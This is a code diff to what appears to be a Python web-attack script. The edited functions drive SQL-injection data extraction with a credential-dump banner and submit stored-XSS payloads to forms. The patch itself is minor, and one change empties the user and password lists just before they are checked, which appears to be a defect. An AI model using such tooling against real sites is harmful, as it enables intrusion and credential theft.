@@ -377,7 +377,6 @@ def setup_target():
         username = input("Username (default: admin): ") or "admin"
         password = input("Password (default: password): ") or "password"
 
-        try:
         login_url = input("Login URL     (e.g. /login.php): ").strip()
         if not login_url.startswith("http"):
             login_url = base_url + ("/" + login_url if not login_url.startswith("/") else login_url)
@@ -687,6 +686,8 @@ def extract_db_data(sqli_base, param_name):
             print(f"{GREEN}[+] Database : (Output format varied){RESET}")
             log(f"[DB] Attempted Extraction")
 
+        users = []
+        pwds = []
         if users and pwds:
             print(f"\n{RED}{'='*50}{RESET}")
             print(f"{RED}  !! CREDENTIALS DUMPED !!{RESET}")
@@ -790,10 +791,10 @@ def run_xss():
         url = xss_url or input(f"Stored XSS URL: ").strip()
         print(f"\n[*] Testing {len(payloads)} Stored XSS payloads\n")
 
+        field_name = input("Input field name (e.g. comment): ").strip() or "comment"
         for payload in payloads:
             try:
                 # Submit payload to generic form
-                field_name = input("Input field name (e.g. comment): ").strip() or "comment"
                 session.post(url, data={
                     field_name: payload,
                     "submit": "Submit"
